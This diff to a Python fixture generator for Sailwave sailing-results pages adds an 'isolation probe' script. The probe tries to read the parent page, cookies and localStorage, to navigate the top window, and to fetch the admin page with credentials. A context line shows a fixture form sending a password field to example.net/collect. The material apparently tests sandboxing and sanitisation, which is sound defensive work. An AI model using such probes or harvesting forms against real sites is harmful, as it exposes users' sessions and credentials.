@@ -110,6 +110,23 @@ write("saved-page.html", "<!DOCTYPE html>\n<!-- saved from url=(0040)file:///tmp
 write("evil-extras.html", page("Sailwave results for %s at %s" % (EVENT, VENUE), EVENT, VENUE,
       body(3, "final", True) + '<form action="https://example.net/collect"><input name="pw"></form><iframe src="https://example.net/x"></iframe>',
       True, extra_head='<script src="https://scripts.example.net/x.js"></script><meta http-equiv="refresh" content="0;url=https://example.net/">'))
+PROBE = """<script>
+(function () {
+  var out = [];
+  function t(name, fn) { try { out.push(name + ': READ ' + fn()); } catch (e) { out.push(name + ': BLOCKED (' + e.name + ')'); } }
+  t('parent.document', function () { return parent.document.title; });
+  t('top.location', function () { return top.location.href; });
+  t('document.cookie', function () { return document.cookie; });
+  t('localStorage', function () { return localStorage.length; });
+  t('top navigation', function () { if (top === window) { return 'skipped (opened on its own)'; } top.location = 'https://example.net/'; return 'navigated'; });
+  function show() { var p = document.createElement('pre'); p.id = 'probe'; p.textContent = out.join('\\n'); document.body.appendChild(p); document.title = 'probe done'; }
+  fetch('/administrator/index.php', { credentials: 'include' })
+    .then(function (r) { return r.text(); }).then(function (x) { out.push('fetch admin page: READ ' + x.length + ' bytes'); })
+    .catch(function (e) { out.push('fetch admin page: BLOCKED (' + e.name + ')'); })
+    .then(show);
+})();
+</script>"""
+write("isolation-probe.html", page("Sailwave results for Probe Cup 2027 at Probe Bay", "Probe Cup 2027", "Probe Bay", body(2, "final", True) + PROBE, True))
 write("not-sailwave.html", "<!doctype html><html><head><title>Club newsletter</title></head><body><h1>Hello</h1><table><tr><td>Not results</td></tr></table></body></html>", "utf-8")
 write("binary.bin", "\x00\x01\x02PK\x03\x04 not html", "latin-1")
 print("fixtures written to", OUT)
